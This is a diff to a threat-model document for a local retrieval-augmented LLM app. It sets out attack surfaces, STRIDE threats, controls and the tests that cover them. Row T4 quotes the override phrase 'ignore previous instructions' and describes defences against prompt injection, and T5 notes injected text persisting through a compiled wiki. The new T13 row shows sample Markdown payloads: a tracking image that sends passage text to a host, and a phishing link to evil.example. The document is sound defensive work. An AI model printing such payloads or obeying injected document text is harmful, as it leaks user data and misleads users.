@@ -63,7 +63,7 @@ security review.
 | Filesystem reads | Local folder connector (`/ingest`, `/sources`), watcher |
 | Untrusted content | Every ingested file → chunk text → LLM prompt; LLM-compiled wiki pages; every synced email → extraction prompt (anyone can send the user an email) |
 | OAuth | Drive and Gmail auth URL + callback (state cookie each) |
-| Frontend | Static bundle served by nginx; Markdown rendering of model output |
+| Frontend | Static bundle served by nginx (strict CSP) or by the Vite dev server (no CSP); Markdown rendering of model output, which can quote document text (T6, T13) |
 | Supply chain | `uv.lock`, `package-lock.json`, Docker base images, GitHub Actions |
 
 ## 4. Threats (STRIDE-style) and controls
@@ -75,7 +75,7 @@ security review.
 | T3 | Upload path traversal writes outside the temp dir | `_safe_relative_path` rejects absolute, drive-letter and `..` paths | ✅ mitigated |
 | T4 | Hostile document hijacks the answer ("ignore previous instructions…") | Chunks fenced in `<document>` blocks inside an untrusted `<context>`, delimiter look-alikes neutralised, system prompt forbids following document instructions, refusal contract unchanged; golden-set `injection` cases — #27 | ✅ mitigated (defence in depth; no prompt-level defence is absolute) |
 | T5 | Injected instructions persist via the LLM-compiled wiki | Wiki chunks go through the same fenced answer prompt as raw chunks | ⚠️ partial — a compiled wiki page can still *paraphrase* hostile text; recompile after removing a bad source |
-| T6 | XSS via model output or document text rendered in the UI | `react-markdown` without raw HTML (no `rehype-raw`), React escaping; strict CSP (`script-src 'self'`, no inline/eval) as a backstop — #28 | ✅ mitigated |
+| T6 | XSS via model output or document text rendered in the UI | `react-markdown` without raw HTML (no `rehype-raw`), React escaping, `javascript:`/`data:` hrefs never become links (`SafeMarkdown`, #253); strict CSP (`script-src 'self'`, no inline/eval) as a backstop in the Docker/nginx build — #28. The Vite dev server (`:5175`) sends **no CSP**, so in development the renderer is the only control | ✅ mitigated |
 | T7 | Clickjacking / MIME sniffing / referrer leaks | `frame-ancestors 'none'` + `X-Frame-Options: DENY`, `nosniff`, `Referrer-Policy: no-referrer` — #28 | ✅ mitigated (Docker/nginx build; the Vite dev server sets none of these) |
 | T8 | Vulnerable dependency or leaked secret lands in the repo | `security.yml`: pip-audit (hashed `uv.lock`), `npm audit --audit-level=high`, gitleaks over full history on every PR (any base branch) + weekly; Dependabot — #26, #21 | ✅ mitigated |
 | T9 | Drive token theft | Token never returned to the browser; written `0600`; scope `drive.readonly`; feature disabled by default; OAuth `state` checked against an HttpOnly cookie | ✅ mitigated (relies on A3/A7 at rest) |
@@ -86,6 +86,7 @@ security review.
 | T10 | Local DoS: long LLM jobs (wiki compile, HyDE, high mode) starve the machine | Wiki auto-compile off by default (#7); single-job guards (409) on ingest/wiki/source sync; a foreign page can no longer start one (S1, #98) | ⚠️ accepted for single-user (only the user and local processes can start jobs) |
 | T11 | Error details (exception text, paths) returned to the client | — | ⚠️ accepted: the only client is the user; S1/S2 remove third-party readers |
 | T12 | Other local processes reach Ollama/API/Postgres on loopback | — | ⚠️ accepted by A3 |
+| T13 | **Document-supplied Markdown in answers**: an answer quotes (or a hostile document steers it into printing, #252) `![x](http://host/pixel?d=…)`, so the browser fetches a URL built from passage text with no click; or `[your bank](http://evil.example/login)` hides a phishing destination behind trusted text | Every answer renders through `SafeMarkdown` (`frontend/src/components/SafeMarkdown.tsx`): an image becomes its alt text and URL as plain text (no `img`; `picture`/`source`/`video`/`audio`/`iframe`/`object`/`embed` are dropped); only absolute `http:`/`https:`/`mailto:` links become anchors, opened with `target="_blank"` and `rel="noopener noreferrer nofollow"`, and the real host (punycode for look-alike hosts) or address follows any link text that is not already the URL or that host; every other scheme and relative URL renders as text. Holds on the dev server too; the nginx CSP (`img-src 'self' data:`) stays as defence in depth — #253 | ✅ mitigated (a link still opens if clicked: the control is that its destination is visible) |
 
 ## 5. Operating guidance
 
@@ -108,6 +109,7 @@ security review.
 | Scanning workflow contract | `backend/tests/test_security_workflow.py`; `Security` workflow in Actions |
 | Prompt fencing | `backend/tests/test_prompt_injection.py`; golden-set `injection` cases (`pytest -m eval`) |
 | nginx headers/CSP | `backend/tests/test_frontend_nginx.py`; manual browser check documented in PR #96 (0 CSP violations) |
+| Answer Markdown: no fetching elements, honest links | `frontend/src/components/SafeMarkdown.test.tsx`, `ChatMessage.test.tsx`; Playwright `frontend/e2e/answer-markdown.e2e.ts` (dev server, no CSP: no request reaches the image host) |
 | Upload path traversal | `backend/tests/test_api.py` upload tests |
 | Host / Origin guards, upload caps, middleware order | `backend/tests/test_request_guards.py` |
 | MCP server: off by default, stdio only, three read-only tools, size caps | `backend/tests/test_mcp_server.py`, `backend/tests/test_mcp_tools.py` |
